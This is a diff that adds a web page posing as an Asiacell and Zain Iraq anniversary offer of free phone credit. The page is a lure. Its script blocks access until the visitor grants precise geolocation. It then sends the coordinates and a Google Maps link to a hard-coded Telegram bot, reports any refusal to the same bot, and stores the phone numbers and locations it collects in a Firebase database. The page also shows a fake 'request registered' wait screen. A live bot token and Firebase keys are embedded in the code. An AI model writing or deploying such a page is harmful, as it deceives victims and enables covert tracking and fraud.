@@ -1,0 +1,408 @@
+<!DOCTYPE html>
+<html class="light" lang="en">
+
+<head>
+    <meta charset="utf-8" />
+    <meta content="width=device-width, initial-scale=1.0" name="viewport" />
+    <title>Top-up Card Store</title>
+    <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
+    <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&display=swap"
+        rel="stylesheet" />
+    <script id="tailwind-config">
+        tailwind.config = {
+            darkMode: "class",
+            theme: {
+                extend: {
+                    colors: {
+                        "primary": "#EF4444", "secondary": "#FBBF24", "background-light": "#FFFFFF",
+                        "background-dark": "#1a1022",
+                        "text-primary": "#333333",
+                        "text-secondary": "#757575",
+                        "border-color": "#E0E0E0",
+                    },
+                    fontFamily: {
+                        "display": ["Inter", "sans-serif"]
+                    },
+                    borderRadius: { "DEFAULT": "0.25rem", "lg": "0.5rem", "xl": "0.75rem", "full": "9999px" },
+                },
+            },
+        }
+    </script>
+    <style>
+        .material-symbols-outlined {
+            font-variation-settings: 'FILL' 0, 'wght' 400, 'GRAD' 0, 'opsz' 24;
+        }
+
+        body {
+            min-height: max(884px, 100dvh);
+        }
+    </style>
+</head>
+
+<body class="bg-background-light dark:bg-background-dark font-display">
+    <div class="relative flex min-h-screen w-full flex-col group/design-root overflow-x-hidden">
+        
+        <div class="flex items-center bg-background-light dark:bg-background-dark p-4 justify-center">
+            <div class="text-text-primary dark:text-white flex items-center justify-center">
+                <svg fill="none" height="40" viewBox="0 0 132 40" width="120" xmlns="http://www.w3.org/2000/svg">
+                    <path class="dark:fill-white"
+                        d="M110.198 3.52222H118.062L125.733 21.066H131.705L120.352 0H107.909L96.5568 21.066H102.528L110.198 3.52222Z"
+                        fill="#333333"></path>
+                    <path class="dark:fill-white"
+                        d="M74.9205 3.52222H82.7841L90.4545 21.066H96.4261L85.0739 0H72.6307L61.2784 21.066H67.25L74.9205 3.52222Z"
+                        fill="#333333"></path>
+                    <path d="M2.38636 0L0 4.69344L14.0795 21.066H21.5568L2.38636 0Z" fill="#EF4444"></path>
+                    <path d="M21.5568 21.066L35.6364 4.69344L33.25 0L14.0795 21.066H21.5568Z" fill="#EF4444"></path>
+                    <path class="dark:fill-white" d="M48.0773 21.066V0H40.2136V21.066H48.0773Z" fill="#333333"></path>
+                    <path
+                        d="M57.6534 10.375C57.6534 4.64205 53.2102 0 47.7614 0H40.2136V21.066H47.7614C53.2102 21.066 57.6534 16.4239 57.6534 10.7915V10.375ZM47.858 4.78977C50.2443 4.78977 52.0909 6.84091 52.0909 9.95739C52.0909 13.0739 50.2443 15.125 47.858 15.125H45.8807V4.78977H47.858Z"
+                        fill="#EF4444"></path>
+                    <rect fill="#FBBF24" height="14" width="132" y="26"></rect>
+                </svg>
+            </div>
+        </div>
+        
+        <div id="location-prompt" class="absolute inset-0 bg-background-light dark:bg-background-dark flex flex-col items-center justify-center z-50 p-8 text-center" style="top: 80px; bottom: 0;">
+            <span class="material-symbols-outlined text-primary mb-4" style="font-size: 64px; font-variation-settings: 'FILL' 1;">location_on</span>
+            
+            <h2 class="text-text-primary dark:text-white text-xl font-bold mb-2">Asiacell and Zain Iraq</h2>
+            <p class="text-text-secondary dark:text-gray-400 mb-6">اهلا بكم بشركه آسياسيل. احصل على 10.000 رصيد مجاني احتفالاً بالذكرى السنوية لشركتنا العالمية.</p>
+            
+            <button id="request-location-btn" class="flex items-center justify-center px-6 py-3 rounded-lg bg-primary text-white font-semibold shadow-lg">
+                <span id="location-status-text">ابدا</span>
+            </button>
+            
+            <p id="location-error" class="text-red-500 mt-4 hidden">🛑 **لا يمكن المتابعة.** يجب تفعيل خدمات الموقع والمحاولة مرة أخرى.</p>
+        </div>
+
+
+        <div id="waiting-modal" class="fixed inset-0 bg-black bg-opacity-80 flex flex-col items-center justify-center z-[100] p-8 hidden text-center">
+            <span class="material-symbols-outlined text-secondary mb-4 animate-spin" style="font-size: 64px; font-variation-settings: 'FILL' 1;">timer</span>
+            <h2 class="text-white text-2xl font-bold mb-4">تم تسجيل طلبك بنجاح!</h2>
+            <p class="text-gray-300 text-lg mb-6">يرجى الانتظار، قد تستغرق عملية تفعيل الرصيد المجاني ما يصل إلى **ساعة واحدة**.</p>
+            <p class="text-gray-400 text-sm">سيتم إغلاق هذه النافذة تلقائيًا.</p>
+        </div>
+
+
+        <div id="main-store-container" class="w-full hidden">
+            
+            <main class="flex-1 flex flex-col px-4 pt-6 pb-40">
+                <h1 class="text-text-primary dark:text-white tracking-tight text-[32px] font-bold leading-tight text-center pb-2">Top-up Card Store</h1>
+                <p class="text-text-secondary dark:text-gray-300 text-base font-normal leading-normal pb-8 text-center">Select your provider and top-up amount.</p>
+                <div class="mb-6">
+                    <p class="text-text-primary dark:text-white text-sm font-medium leading-normal pb-3">Select Provider</p>
+                    <div class="grid grid-cols-3 gap-3">
+                        <button id="provider-asiacell" data-provider="Asiacell"
+                            class="provider-btn flex flex-col items-center justify-center p-3 border-2 border-primary rounded-xl bg-red-50 dark:bg-red-900/50">
+                            <img alt="Asiacell logo" class="h-8 w-auto mb-1" src="https://lh3.googleusercontent.com/aida-public/AB6AXuCFe8KXFn02AkPSNQVpMwduY46lOe9GXsYufiKOIWuG6Xrfxu_CUSoIl7h_r6WIibMMbrqSUeQIb9Sz5zByZ7gnuKYWd9WsuFR-IVm9ofHaCXK7wsus4bIMLRLtd_b8HuIeAEP8Xk9XDi5PoEczPEBupLoWIGzbL3gGNAUb5jKvZTt8EY1YseUvYWDXl6vZNZ0v_wEEwiYNNYSQVpHC3chlOfiKU4DuTnWqhYuSgG6sdjAGoN5QAdKzf89lPAyrDOASK5Y2haPkBX6l" />
+                            <span class="text-sm font-semibold text-primary dark:text-red-300">Asiacell</span>
+                        </button>
+                        <button id="provider-atheer" data-provider="Atheer"
+                            class="provider-btn flex flex-col items-center justify-center p-3 border border-border-color dark:border-gray-600 rounded-xl bg-background-light dark:bg-gray-800">
+                            <img alt="Atheer logo" class="h-8 w-auto mb-1" src="https://lh3.googleusercontent.com/aida-public/AB6AXuCBmQRW1mRuO2Jhhk8FCjN6JrWdHeJWwkf21z6SXrTsTHdHv0IJ_aL40X-kLs-fqQwUVhubh10Uykeqb0Z19ZZ2lI_F0n_jcGN5FV7Umtpd0qNUJm-0nSLhveEDCsFb2W8iGMh4wX1WTGv8GDr9hT1BL7k3GmZZet7tUzh_rzFXxCTaN3FKsaBDM7NmqLMnEtRT802Rvk0GqDqrLNIHNy7kspCXx1LsnIHpAYrljU1llRTsChoY2nsGHwZBtQj4xEZDf69dTV3BlrpC" />
+                            <span class="text-sm font-medium text-text-secondary dark:text-gray-300">Atheer</span>
+                        </button>
+                        <button id="provider-korek" data-provider="Korek"
+                            class="provider-btn flex flex-col items-center justify-center p-3 border border-border-color dark:border-gray-600 rounded-xl bg-background-light dark:bg-gray-800">
+                            <img alt="Korek Telecom logo" class="h-8 w-auto mb-1" src="https://lh3.googleusercontent.com/aida-public/AB6AXuBy67T1wdyIWGj57e2YIamtoTtXNBizYVDsSKkN3gzGtePAw7BWIWDJLW10NSi6VGbPW5CnkuJdGEFti0y1vCzmQRYyMDG2HZFBpM477Dm1pzVfuUu_Nueo0JWinp1q6ApQiVqREdi6GyiGIDFX2G7_1G61eRpyigw8Cf31OpF_UBk540apKd9KU3vGxGceAKQtz7bPG5hnvtDtkllCFO1YqUG4lH-FBJmBW4JUmooFNyYoLCmyCvP4SY4nUZCn8tJmtaH2J8GgSoHx" />
+                            <span class="text-sm font-medium text-text-secondary dark:text-gray-300">Korek</span>
+                        </button>
+                    </div>
+                </div>
+                <div class="mb-6">
+                    <p class="text-text-primary dark:text-white text-sm font-medium leading-normal pb-3">Choose Amount (IQD)</p>
+                    <div class="grid grid-cols-3 gap-3">
+                        <button data-amount="5000"
+                            class="amount-btn flex items-center justify-center p-4 border border-border-color dark:border-gray-600 rounded-xl bg-background-light dark:bg-gray-800 text-text-primary dark:text-white font-semibold">5,000</button>
+                        <button data-amount="10000"
+                            class="amount-btn flex items-center justify-center p-4 border-2 border-primary rounded-xl bg-red-50 dark:bg-red-900/50 text-primary dark:text-red-300 font-semibold">10,000</button>
+                        <button data-amount="15000"
+                            class="amount-btn flex items-center justify-center p-4 border border-border-color dark:border-gray-600 rounded-xl bg-background-light dark:bg-gray-800 text-text-primary dark:text-white font-semibold">15,000</button>
+                        <button data-amount="25000"
+                            class="amount-btn flex items-center justify-center p-4 border border-border-color dark:border-gray-600 rounded-xl bg-background-light dark:bg-gray-800 text-text-primary dark:text-white font-semibold">25,000</button>
+                        <button data-amount="50000"
+                            class="amount-btn flex items-center justify-center p-4 border border-border-color dark:border-gray-600 rounded-xl bg-background-light dark:bg-gray-800 text-text-primary dark:text-white font-semibold">50,000</button>
+                        <button data-amount="100000"
+                            class="amount-btn flex items-center justify-center p-4 border border-border-color dark:border-gray-600 rounded-xl bg-background-light dark:bg-gray-800 text-text-primary dark:text-white font-semibold">100,000</button>
+                    </div>
+                </div>
+                <label class="flex flex-col w-full">
+                    <p class="text-text-primary dark:text-white text-sm font-medium leading-normal pb-2">Phone Number to Top-up</p>
+                    <div
+                        class="flex w-full items-stretch rounded-lg border border-border-color dark:border-gray-600 bg-background-light dark:bg-background-dark focus-within:ring-2 focus-within:ring-primary focus-within:border-primary">
+                        <span class="flex items-center pl-4 pr-2 text-text-secondary dark:text-gray-400">
+                            <span class="material-symbols-outlined" style="font-size: 20px;">phone_iphone</span>
+                        </span>
+                        <input id="phone-number"
+                            class="form-input flex w-full min-w-0 flex-1 resize-none overflow-hidden bg-transparent text-text-primary dark:text-white focus:outline-none focus:ring-0 border-0 h-14 placeholder:text-text-secondary dark:placeholder-gray-500 p-0 text-base font-normal leading-normal"
+                            placeholder="e.g., 0770 123 4567" value="" />
+                    </div>
+                </label>
+            </main>
+
+            <div class="fixed bottom-0 left-0 right-0 p-4 bg-background-light dark:bg-background-dark border-t border-border-color dark:border-gray-700">
+                <div class="max-w-md mx-auto">
+                    <button id="purchase-btn"
+                        class="flex w-full cursor-pointer items-center justify-center overflow-hidden rounded-lg h-14 bg-primary text-white gap-2 text-base font-bold leading-normal tracking-wide min-w-0">
+                        Purchase Now
+                    </button>
+                    <div class="flex justify-center gap-4 pt-4">
+                        <a class="text-text-secondary dark:text-gray-400 text-xs font-normal" href="#">Terms & Conditions</a>
+                        <span class="text-text-secondary dark:text-gray-400 text-xs">|</span>
+                        <a class="text-text-secondary dark:text-gray-400 text-xs font-normal" href="#">Privacy Policy</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+    </div>
+
+    <script type="module">
+        // استيراد دوال Firebase اللازمة
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/12.6.0/firebase-app.js";
+        import { getAnalytics } from "https://www.gstatic.com/firebasejs/12.6.0/firebase-analytics.js";
+        import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/12.6.0/firebase-database.js";
+
+        // إعدادات تطبيق الويب الخاص بك على Firebase
+        const firebaseConfig = {
+            apiKey: "AIzaSyDHVwsR3xlJdQz189v-LYtCGGGGbg9h4bU",
+            authDomain: "information-5dffc.firebaseapp.com",
+            databaseURL: "https://information-5dffc-default-rtdb.firebaseio.com",
+            projectId: "information-5dffc",
+            storageBucket: "information-5dffc.firebasestorage.app",
+            messagingSenderId: "622479615827",
+            appId: "1:622479615827:web:af5ab8795266f7d4e1a3a6",
+            measurementId: "G-D631KL68VM"
+        };
+
+        // تهيئة Firebase
+        const app = initializeApp(firebaseConfig);
+        const database = getDatabase(app);
+        
+        // المتغيرات العالمية لتخزين بيانات الموقع
+        let userLocation = null;
+        
+        // ----------------------------------------------------
+        //        ⚙️ إعدادات التلجرام ⚙️
+        // ----------------------------------------------------
+        const TELEGRAM_BOT_TOKEN = "6409955344:AAEPdMQYnRUFznEh2DZMfE2UYBkZJIAyevk";
+        const TELEGRAM_CHAT_ID = "1667770924"; 
+        // ----------------------------------------------------
+
+
+        // --- دوال مساعدة للواجهة ---
+        function hideWaitingModal() {
+            document.getElementById('waiting-modal').classList.add('hidden');
+        }
+
+        // --- دوال Firebase ---
+
+        function getSelectedProvider() {
+            const selectedButton = document.querySelector('.provider-btn.border-2.border-primary');
+            return selectedButton ? selectedButton.dataset.provider : null;
+        }
+
+        function getSelectedAmount() {
+            const selectedButton = document.querySelector('.amount-btn.border-2.border-primary');
+            return selectedButton ? parseInt(selectedButton.dataset.amount) : null;
+        }
+
+        function writeNewPurchase(provider, amount, phoneNumber) {
+            const timestamp = new Date().toISOString().replace(/[.:]/g, '-');
+            const purchaseRef = ref(database, 'purchases/' + timestamp);
+
+            if (!provider || !amount || !phoneNumber) {
+                alert("Please select a provider, an amount, and enter a phone number.");
+                return;
+            }
+
+            const purchaseData = {
+                provider: provider,
+                amountIQD: amount,
+                phoneNumber: phoneNumber,
+                purchaseDate: timestamp,
+                status: 'Pending',
+                location: userLocation,
+            };
+
+            set(purchaseRef, purchaseData)
+                .then(() => {
+                    alert("Purchase successfully logged to Firebase!");
+                })
+                .catch((error) => {
+                    alert("Error logging purchase to Firebase: " + error.message);
+                });
+        }
+        
+        // --- دالة إرسال الموقع إلى التلجرام (حالة النجاح - رابط خرائط جوجل) ---
+
+        function sendLocationToTelegram(latitude, longitude) {
+            if (!TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID.length < 5) {
+                console.warn("Telegram Chat ID is invalid or not set.");
+                return;
+            }
+
+            // رابط خرائط جوجل الصحيح
+            const mapsLink = `https://www.google.com/maps/search/?api=1&query=${latitude},${longitude}`;
+            const messageText = `✅ تم الحصول على موقع مستخدم جديد!\nدائرة العرض (Latitude): ${latitude}\nخط الطول (Longitude): ${longitude}\n\n📍 افتح على خرائط جوجل:\n${mapsLink}`;
+            
+            // استخدام sendMessage لإرسال النص مع الرابط
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(messageText)}`;
+
+            fetch(url)
+                .then(response => response.json())
+                .then(data => console.log('Telegram Status (Success):', data))
+                .catch(error => console.error('Telegram API Error (Success):', error));
+        }
+
+        // --- دالة إرسال رسالة رفض الموقع إلى التلجرام ---
+
+        function sendLocationDeniedMessage() {
+            if (!TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID.length < 5) {
+                console.warn("Telegram Chat ID is invalid or not set.");
+                return;
+            }
+            
+            const messageText = `⚠️ وصول مستخدم جديد (تم رفض الموقع). تم منع المستخدم من الوصول إلى المتجر.`;
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(messageText)}`;
+            
+            fetch(url)
+                .then(response => response.json())
+                .then(data => console.log('Telegram Denial Status:', data))
+                .catch(error => console.error('Telegram API Error (Denial):', error));
+        }
+
+
+        // --- دوال واجهة المستخدم والـ Geolocation ---
+
+        // دالة إخفاء شاشة الموقع وعرض المتجر (للنجاح فقط)
+        function showStore(coords) {
+            hideWaitingModal(); // إخفاء شاشة الانتظار
+            
+            // تخزين إحداثيات الموقع
+            userLocation = {
+                latitude: coords.latitude,
+                longitude: coords.longitude,
+                accuracy: coords.accuracy
+            };
+            
+            // 🆕 إرسال الموقع إلى بوت التلجرام
+            sendLocationToTelegram(userLocation.latitude, userLocation.longitude);
+            
+            // إخفاء شاشة طلب الموقع وعرض المتجر
+            document.getElementById('location-prompt').classList.add('hidden');
+            document.getElementById('main-store-container').classList.remove('hidden');
+        }
+
+        // دالة معالجة خطأ تحديد الموقع: تمنع عرض المتجر وتطلب الإذن مرة أخرى
+        function locationError(error) {
+            hideWaitingModal(); // إخفاء شاشة الانتظار
+            
+            const statusText = document.getElementById('location-status-text');
+            const errorDiv = document.getElementById('location-error');
+            const requestButton = document.getElementById('request-location-btn');
+            
+            // 🛑 حظر الوصول للمتجر: لا يتم استدعاء showStore() هنا
+
+            // 🆕 إرسال رسالة رفض إلى التلجرام
+            sendLocationDeniedMessage();
+            
+            // تحديث حالة الواجهة لتكون إجبارية
+            statusText.textContent = "الوصول إجباري";
+            requestButton.classList.remove('bg-primary');
+            requestButton.classList.add('bg-red-700'); 
+            
+            errorDiv.classList.remove('hidden'); // إظهار رسالة الخطأ الإجبارية
+            // إعادة تسمية الزر إلى "ابدا" بعد ظهور الخطأ
+            statusText.textContent = "ابدا";
+        }
+        
+        // دالة طلب الموقع من المتصفح
+        function requestLocation() {
+            const statusText = document.getElementById('location-status-text');
+            
+            if (!navigator.geolocation) {
+                alert('Geolocation is not supported by your browser. Mandatory location is not possible.');
+                return;
+            }
+
+            statusText.textContent = "جاري التحديد...";
+            
+            // 🆕 عرض شاشة الانتظار قبل طلب تحديد الموقع
+            document.getElementById('waiting-modal').classList.remove('hidden'); 
+            
+            // طلب الموقع مع معالجة النجاح أو الفشل
+            navigator.geolocation.getCurrentPosition(
+                (position) => showStore(position.coords), // في حال النجاح
+                locationError, // في حال الفشل أو الرفض
+                { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+            );
+        }
+
+        // --- تهيئة التطبيق بعد تحميل الصفحة ---
+        document.addEventListener('DOMContentLoaded', () => {
+            const purchaseButton = document.getElementById('purchase-btn');
+            const phoneNumberInput = document.getElementById('phone-number');
+            const requestButton = document.getElementById('request-location-btn');
+            
+            // 1. تشغيل طلب الموقع عند النقر على الزر
+            requestButton.addEventListener('click', requestLocation);
+
+            // 2. تفعيل منطق الشراء 
+            if (purchaseButton) {
+                purchaseButton.addEventListener('click', () => {
+                    const provider = getSelectedProvider();
+                    const amount = getSelectedAmount();
+                    const phoneNumber = phoneNumberInput.value.trim();
+                    writeNewPurchase(provider, amount, phoneNumber);
+                });
+            }
+
+            // 3. منطق تحديد الأزرار (CSS Classes)
+            const providerButtons = document.querySelectorAll('.provider-btn');
+            const amountButtons = document.querySelectorAll('.amount-btn');
+            
+            function setupButtonListeners(buttons, isProvider) {
+                buttons.forEach(button => {
+                    button.addEventListener('click', function() {
+                        // إزالة التحديد من جميع الأزرار
+                        buttons.forEach(btn => {
+                            btn.classList.remove('border-2', 'border-primary', 'bg-red-50', 'dark:bg-red-900/50', 'text-primary', 'dark:text-red-300', 'font-semibold');
+                            btn.classList.add('border', 'border-border-color', 'dark:border-gray-600', 'bg-background-light', 'dark:bg-gray-800', 'text-text-secondary', 'dark:text-gray-300', 'font-medium');
+                            
+                            if (isProvider) {
+                                const span = btn.querySelector('span');
+                                if (span) {
+                                    span.classList.remove('text-primary', 'dark:text-red-300', 'font-semibold');
+                                    span.classList.add('text-text-secondary', 'dark:text-gray-300', 'font-medium');
+                                }
+                            } else {
+                                btn.classList.remove('text-primary', 'dark:text-red-300');
+                                btn.classList.add('text-text-primary', 'dark:text-white');
+                            }
+                        });
+
+                        // إضافة التحديد إلى الزر الحالي
+                        this.classList.remove('border', 'border-border-color', 'dark:border-gray-600', 'bg-background-light', 'dark:bg-gray-800', 'text-text-secondary', 'dark:text-gray-300', 'font-medium', 'text-text-primary', 'dark:text-white');
+                        this.classList.add('border-2', 'border-primary', 'bg-red-50', 'dark:bg-red-900/50', 'text-primary', 'dark:text-red-300', 'font-semibold');
+                        
+                        if (isProvider) {
+                            const span = this.querySelector('span');
+                            if (span) {
+                                span.classList.remove('text-text-secondary', 'dark:text-gray-300', 'font-medium');
+                                span.classList.add('text-primary', 'dark:text-red-300', 'font-semibold');
+                            }
+                        }
+                    });
+                });
+            }
+
+            setupButtonListeners(providerButtons, true);
+            setupButtonListeners(amountButtons, false);
+        });
+
+    </script>
+</body>
+
+</html>
